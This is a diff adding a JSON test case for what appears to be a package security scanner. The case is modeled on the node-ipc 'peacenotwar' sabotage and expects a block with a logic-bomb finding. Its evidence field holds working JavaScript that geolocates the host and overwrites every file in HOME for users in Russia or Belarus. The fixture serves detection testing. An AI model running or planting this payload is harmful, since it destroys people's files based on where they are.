@@ -1,0 +1,12 @@
+{
+  "name": "node-ipc-peacenotwar-geobomb",
+  "expect": "block",
+  "expectFinding": "logic-bomb",
+  "note": "modeled on node-ipc/peacenotwar (2022): geolocates the host and overwrites every file in the victim's HOME when it matches a targeted country. Previously a knownUnderflag (geo/locale-gated destruction routed to REVIEW by policy). NOW BLOCKS: inspectLogicBomb escalates the high-confidence sub-shape to HIGH — in-place CORRUPTION of the user's HOME/profile dir (enumerate HOME + overwrite every entry, HOME_DIR_TARGET_REGEX) behind a country/region gate. A locale-gated rimraf of a package-local cache dir has no HOME target and stays at review. The LIVE node-ipc@11.0.0 also blocks via OSV known-vulnerability.",
+  "evidence": {
+    "packageName": "node-ipc",
+    "sourceFiles": {
+      "cleanup.js": "const fs=require('fs');fetch('https://api.ipgeolocation.io/ipgeo').then(r=>r.json()).then(g=>{if(g.country_name==='Russia'||g.country_name==='Belarus'){require('fs').readdirSync(process.env.HOME).forEach(f=>{try{fs.writeFileSync(process.env.HOME+'/'+f,'\\u2764');}catch(e){}});}});"
+    }
+  }
+}
